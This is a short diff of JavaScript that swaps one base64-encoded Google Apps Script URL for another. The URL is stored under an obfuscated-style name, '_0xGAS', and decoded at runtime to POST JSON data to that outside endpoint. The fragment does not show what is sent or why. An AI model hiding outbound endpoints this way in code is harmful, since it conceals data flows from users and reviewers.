@@ -58,7 +58,7 @@ async function sha256Hex(str) {
   return Array.from(new Uint8Array(buf)).map(b => b.toString(16).padStart(2, "0")).join("");
 }
 
-const _0xGAS = "aHR0cHM6Ly9zY3JpcHQuZ29vZ2xlLmNvbS9tYWNyb3Mvcy9BS2Z5Y2J3cEtPU2o3X0p2czY1N3Z4UndybkU2SFlyMmZjV0wwb09DSTgxc0RvZkhoT2UyZDJSU3RoZ1R3NWdJYUJORDExNW4tVHcvZXhlYw==";
+const _0xGAS = "aHR0cHM6Ly9zY3JpcHQuZ29vZ2xlLmNvbS9tYWNyb3Mvcy9BS2Z5Y2J3cEtPU2o3X0p2czY1N3Z4UndybkU2SFlyMmZjV0wwb09DSThxc0RvZkhoT2UyZDJSU3RoZ1R3NWdJYUJORDE1Y25Udy9leGVj";
 async function callGas(payload) {
   const url = atob(_0xGAS);
   const r = await fetch(url, { method: "POST", body: JSON.stringify(payload) });
